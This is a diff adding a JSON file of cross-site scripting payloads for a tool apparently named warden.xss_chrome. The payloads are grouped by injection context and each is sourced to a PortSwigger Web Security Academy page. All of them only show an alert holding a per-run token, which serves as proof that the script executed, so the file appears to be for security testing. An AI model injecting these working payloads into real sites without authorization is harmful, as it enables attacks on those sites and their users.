@@ -1,0 +1,60 @@
+{
+  "version": 1,
+  "note": "Confirmed-execution payloads for warden.xss_chrome. Each entry names the context it targets and the PortSwigger Web Security Academy page that publishes it. {{T}} is replaced with the per-run token; a popup must contain that token to count as proof.",
+  "contexts": {
+    "html": [
+      {"payload": "<script>alert('{{T}}')</script>", "source": "https://portswigger.net/web-security/cross-site-scripting/reflected/lab-html-context-nothing-encoded"},
+      {"payload": "<img src=x onerror=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/dom-based/lab-innerhtml-sink"},
+      {"payload": "<svg onload=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/dom-based/lab-document-write-sink"},
+      {"payload": "<body onresize=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-html-context-with-most-tags-and-attributes-blocked"},
+      {"payload": "<x tabindex=1 onfocus=alert('{{T}}') id=x>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-html-context-with-all-standard-tags-blocked"},
+      {"payload": "<svg><animatetransform onbegin=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-some-svg-markup-allowed"},
+      {"payload": "<details open ontoggle=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": "<input autofocus onfocus=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "attr_dq": [
+      {"payload": "\" onmouseover=\"alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-attribute-angle-brackets-html-encoded"},
+      {"payload": "\" autofocus onfocus=\"alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": "\" accesskey=\"x\" onclick=\"alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-canonical-link-tag"},
+      {"payload": "\"><img src=x onerror=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-attribute-angle-brackets-html-encoded"},
+      {"payload": "\"><svg onload=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "attr_sq": [
+      {"payload": "' onmouseover='alert(\"{{T}}\")", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-attribute-angle-brackets-html-encoded"},
+      {"payload": "' autofocus onfocus='alert(\"{{T}}\")", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": "'><img src=x onerror=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "attr_unquoted": [
+      {"payload": " onmouseover=alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": " autofocus onfocus=alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": "><img src=x onerror=alert('{{T}}')>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "js_dq": [
+      {"payload": "\";alert('{{T}}')//", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped"},
+      {"payload": "\"-alert('{{T}}')-\"", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-angle-brackets-html-encoded"},
+      {"payload": "\";alert('{{T}}')}//", "source": "https://portswigger.net/web-security/cross-site-scripting/dom-based/lab-dom-xss-reflected"},
+      {"payload": "</script><script>alert('{{T}}')</script>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped"}
+    ],
+    "js_sq": [
+      {"payload": "';alert('{{T}}')//", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped"},
+      {"payload": "'-alert('{{T}}')-'", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-angle-brackets-html-encoded"},
+      {"payload": "\\';alert('{{T}}')//", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-angle-brackets-double-quotes-encoded-single-quotes-escaped"},
+      {"payload": "</script><script>alert('{{T}}')</script>", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped"}
+    ],
+    "js_template": [
+      {"payload": "${alert('{{T}}')}", "source": "https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-template-literal-angle-brackets-single-double-quotes-backslash-backticks-escaped"}
+    ],
+    "js_code": [
+      {"payload": "alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": ";alert('{{T}}')//", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "comment": [
+      {"payload": "--><script>alert('{{T}}')</script>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"},
+      {"payload": "--!><script>alert('{{T}}')</script>", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ],
+    "url_attr": [
+      {"payload": "javascript:alert('{{T}}')", "source": "https://portswigger.net/web-security/cross-site-scripting/dom-based/lab-jquery-href-attribute-sink"},
+      {"payload": "javascript:alert('{{T}}')//", "source": "https://portswigger.net/web-security/cross-site-scripting/cheat-sheet"}
+    ]
+  }
+}
